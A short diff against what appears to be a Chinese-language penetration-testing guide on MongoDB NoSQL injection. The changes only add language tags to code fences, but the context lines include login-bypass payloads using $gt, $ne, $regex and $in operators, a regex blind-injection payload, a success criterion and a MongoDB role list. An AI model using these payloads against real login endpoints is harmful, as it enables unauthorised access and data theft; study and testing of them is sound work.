@@ -211,7 +211,7 @@ username[$gt]=&password[$gt]=
 username=admin&password[$regex]=.*
 username[$in][0]=admin&username[$in][1]=root&password[$ne]=
 
-```
+```text
 
 **关键判断**: 返回 200 并包含登录成功特征（如 token、redirect、session cookie）即为注入成功。
 
@@ -241,7 +241,7 @@ username[$in][0]=admin&username[$in][1]=root&password[$ne]=
 {"username": {"$regex": "^b"}, "password": {"$ne": ""}}
 ...
 
-```
+```python
 
 #### Python 自动化盲注脚本
 
@@ -459,7 +459,7 @@ db.adminCommand({
 
 ### MongoDB 角色层级参考
 
-```
+```text
 root                    — 最高权限，包含所有角色
 ├─ userAdminAnyDatabase — 管理所有数据库的用户
 ├─ dbAdminAnyDatabase   — 管理所有数据库
